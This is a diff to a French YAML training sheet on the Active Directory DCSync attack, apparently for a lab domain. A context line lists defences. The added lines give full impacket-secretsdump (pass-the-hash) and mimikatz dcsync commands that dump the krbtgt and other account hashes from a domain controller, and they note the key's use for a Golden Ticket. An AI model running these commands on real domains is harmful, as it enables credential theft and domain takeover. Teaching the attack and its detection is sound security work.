@@ -37,5 +37,5 @@ sections:
       - "**Parade** : auditer les deux droits de réplication (BloodHound), retirer ceux des comptes de service, activer les détections de Defender for Identity."
   - titre: Outils
     points:
-      - "Impacket **secretsdump** avec l'option `-just-dc` : on passe le compte, son mot de passe ou son hash, et l'adresse du DC."
-      - "mimikatz `lsadump::dcsync /domain:domaine.lab /user:krbtgt`"
+      - "`impacket-secretsdump -just-dc -hashes :<hash> domaine.lab/administrateur@10.0.0.10` — le mot de passe à la place de `-hashes`, `-just-dc-user krbtgt` pour un seul compte, `-user-status` pour voir les comptes désactivés ; `-k -no-pass` avec un ccache."
+      - "mimikatz `lsadump::dcsync /domain:domaine.lab /dc:dc01.domaine.lab /user:krbtgt /all` — `/user:administrateur` pour un compte précis, `/csv` pour exporter ; la clé obtenue sert au Golden Ticket."
